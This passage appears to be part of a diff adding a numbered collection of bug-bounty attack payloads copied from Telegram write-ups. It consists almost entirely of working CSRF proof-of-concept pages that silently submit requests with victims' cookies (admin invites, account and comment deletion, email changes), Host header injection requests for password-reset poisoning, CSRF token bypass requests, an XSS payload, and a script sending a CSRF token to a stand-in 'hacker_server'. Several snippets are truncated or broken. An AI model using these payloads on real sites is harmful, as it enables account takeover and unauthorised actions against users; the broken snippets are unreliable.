+Host: example.com
+Cookies: ……
+Content-type: application/json
+{}
+```
+
+## 40. Busting CSRF
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CSRF PoC</title>
+</head>
+<body>
+    <script>
+        var email = "attacker@test.com";
+        var contentType = "text/plain; application/json";var xhr = new XMLHttpRequest();
+        xhr.open("POST", "https://example.com/api/rounds/test_round/admin/invite?email=" + email, true);
+        xhr.setRequestHeader("Content-Type", contentType);
+        xhr.withCredentials = true; // Include cookies
+        var payload = JSON.stringify({});
+        xhr.onload = function () {
+            if (xhr.status >= 200 && xhr.status < 300) {
+                console.log('CSRF request sent successfully');
+            } else {
+                console.error('Failed to send CSRF request');
+            }
+        };
+        xhr.send(payload);
+    </script>
+</body>
+</html>
+```
+
+## 41. $1,250 worth of Host Header Injection
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /account/forgotpassword?returnUrl=%2Fconnect%2Fauthorize%2Fcallback HTTP/2
+Host: target.com.
+Cookie: csrf=123;
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate, br
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 207
+Origin: https://target.com
+Referer: https://target.com/account/forgotpassword?returnUrl=%2Fconnect%2F
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Te: trailers
+UserEmail=gdfcg%40gg.jjh&__RequestVerificationToken=CfDJ8GDFIfdscxdswacdqf6U3KlURi0Grkuo8sBP858JcLQAG_cNRggywWo76y3VIxmhy1vfVl4-lHCOhVaoH72y9nkRwyBI4iGQtacDt6yn41XExQXEdk19PEsSpZNdSDZM8JNqdnrmpf8
+```
+
+## 42. $1,250 worth of Host Header Injection
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST https://target.com/account/forgotpassword?returnUrl=%2Fconnect%2F HTTP/2
+Host: target.com.a
+Cookie: csrf=CfDJ8GDFIImEfuZMtjMUAD0wjkSdISqxtWbF9MT0WcjjItWKvv71ykCvBLAfhH45TNQd7Crf9INSWcMvbvgfPDdG1wx-lHyAE5mWs107rzfTUfNSpak2pVHjo7Ff3vK0mltaC4X26-YwDQN1SvOrRTIHFygaQJM
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate, br
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 213
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Te: trailers
+UserEmail=gdfcg%40gg.jjh&__RequestVerificationToken=CfDJ8GDFIImEfuZMtjMUAD0wjkSZZhL3qf6U3KlURi0Grkuo8sBP858JcLQAG_cNRgdsfxsdgywWo76y3VIxmhy1vfVl4-lHCOhVaoH72y9nkRwyBI4iGQtacDt6yn41XExQXEdk19PEsSpZNdSDZM8JNqdnrmpf8
+```
+
+## 43. Bypassing CSRF token validation
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /account/reset HTTP/1.1
+Host: examble.com
+.....
+npassword=qwerty&repassword=qwerty&csrf_token=7Giy8d8f46clpIR53ig8vayJko9
+```
+
+## 44. Bypassing CSRF token validation
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /account/reset HTTP/1.1
+Host: examble.com
+.....
+npassword=qwerty&repassword=qwerty
+```
+
+## 45. Bypassing CSRF token validation
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET /account?email=info@examble.com HTTP/1.1
+Host: examble.com
+```
+
+## 46. Bypassing CSRF token validation
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /account/change-email HTTP/1.1
+Host: example.com
+Cookie: session=1DQGdzYbOJQzLP7460tfyiv3do7MjyPw; csrf=R8ov2YBfTYmzFyjit8o2hKBuoIjXXVpa
+.....
+email=info@attack.com&csrf=R8ov2YBfTYmzFyjit8o2hKBuoIjXXVpa
+```
+
+## 47. Ctrl+C, Ctrl+V, and a $500 Surprise
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<html>
+  <body>
+  <script>history.pushState('', '', '/')</script>
+    <form action="https://www.redditgifts.com/comments/delete/`id`/">
+      <input type="submit" value="Submit request" />
+    </form>
+  </body>
+</html>
+```
+
+## 48. CSRF Attack — 0 click account delete - 1st write-up
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /ru/status/
+Host: xyz.com
+Cookies: blah-blah
+```
+
+## 49. CSRF Attack — 0 click account delete - 1st write-up
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<html>
+  <body>
+  <script>history.pushState('', '', '/')</script>
+    <form action="
+      <input type="hidden" name="status" value="yes" />
+      <input type="submit" value="Submit request" />
+    </form>
+  </body>
+</html>
+```
+
+## 50. CSRF Attack — 0 click account delete - 1st write-up
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<script>
+ window.onload = function(){
+ var input = document.getElementById(‘clickButton’);
+ input.form.submit();
+}
+</script>
+```
+
+## 51. CSRF Attack — 0 click account delete - 1st write-up
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<html>
+ <body>
+ <script>
+ window.onload = function(){
+ var input = document.getElementById('clickButton');
+ input.form.submit();
+}
+</script>
+ <script>history.pushState('', '', '/')</script>
+ <form action="
+ <input type="hidden" name="status" value="yes" />
+ <meta name="referrer" content="never">
+ <input id="clickButton" type="submit" value="Submit request" />
+ </form>
+ </body>
+</html>
+```
+
+## 52. Dollars and Detectives
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>CSRF Trigger</title>
+</head>
+<body>
+  <form id="csrf-form" action="https://redacted.com/api/firebase-config-upload" method="POST">
+    <input type="hidden" name="data" value='{"data":"value"}'>
+    <input type="hidden" name="appId" value='<svg/onload=alert()>'>
+    <input type="hidden" name="filetype" value="json">
+    <input type="submit" value="Trigger CSRF">
+  </form>
+  <script>
+    // Automatically submit the form when the page loads
+    document.getElementById('csrf-form').submit();
+  </script>
+</body>
+</html>
+```
+
+## 53. Explaining vulnerabilities
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+var token = document.getElementsById('CSRF-TOKEN')[0];
+var xhr = new XMLHttpRequest();
+xhr.open("GET", "http://hacker_server/?token="+token, true);
+xhr.send(null);
+```
